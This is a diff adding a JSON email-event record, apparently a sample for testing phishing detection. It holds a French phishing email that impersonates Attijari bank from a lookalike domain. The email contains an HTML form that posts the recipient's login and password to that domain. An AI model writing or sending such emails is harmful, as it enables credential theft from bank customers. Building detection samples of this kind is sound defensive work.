@@ -1,0 +1,7 @@
+{
+  "event_type": "email",
+  "sender_email": "security@attijari-mobile-verify.com",
+  "recipient_email": "client@societe.tn",
+  "subject": "Votre session a expiré",
+  "body": "Reconnectez-vous: <form action='https://attijari-mobile-verify.com/submit'><input name='identifiant'><input type='password' name='mot de passe'></form>"
+}
